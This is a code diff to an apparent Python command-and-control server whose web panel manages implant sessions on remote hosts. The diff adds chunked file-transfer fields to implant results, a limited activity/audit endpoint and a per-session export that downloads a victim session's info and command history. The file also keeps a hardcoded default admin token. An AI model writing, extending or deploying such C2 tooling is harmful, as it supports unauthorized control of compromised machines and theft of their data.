@@ -17,7 +17,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from socketserver import StreamRequestHandler, ThreadingTCPServer
 from urllib.parse import parse_qs, unquote, urlparse
 
-VERSION = "2.5.1"
+VERSION = "2.6.0"
 START_TIME = time.time()
 TOKEN = os.environ.get("PANEL_TOKEN", "wta-admin-8443")
 C2_HOST = os.environ.get("C2_HOST", "0.0.0.0")
@@ -147,6 +147,9 @@ def process_implant_result(sid, msg):
         "filename": msg.get("filename", ""),
         "ts": time.time(),
     }
+    for key in ("total", "offset", "eof", "length", "truncated"):
+        if key in msg:
+            result[key] = msg[key]
     with sess.lock:
         sess.history.append(result)
         if len(sess.history) > 400:
@@ -401,9 +404,13 @@ class PanelHandler(BaseHTTPRequestHandler):
                 "uptime": time.time() - START_TIME,
             })
 
-        if path == "/api/audit":
+        if path == "/api/audit" or path == "/api/activity":
+            try:
+                limit = int(q.get("limit", ["200"])[0])
+            except ValueError:
+                limit = 200
             with state.lock:
-                return self._send(200, {"events": list(state.audit)})
+                return self._send(200, {"events": list(state.audit)[-max(1, min(limit, 500)):]})
 
         if path == "/api/implant":
             host = q.get("host", ["C2_HOST"])[0]
@@ -445,6 +452,14 @@ class PanelHandler(BaseHTTPRequestHandler):
                     data["info"] = sess.info
                     data["history"] = list(sess.history)
                 return self._send(200, data)
+            if len(parts) == 4 and parts[3] == "export":
+                with sess.lock:
+                    payload = sess.summary()
+                    payload["info"] = sess.info
+                    payload["history"] = list(sess.history)
+                return self._send(200, payload,
+                                  extra={"Content-Disposition": 'attachment; filename="%s.json"' % sid})
+
             if len(parts) == 4 and parts[3] == "history":
                 try:
                     limit = int(q.get("limit", ["50"])[0])
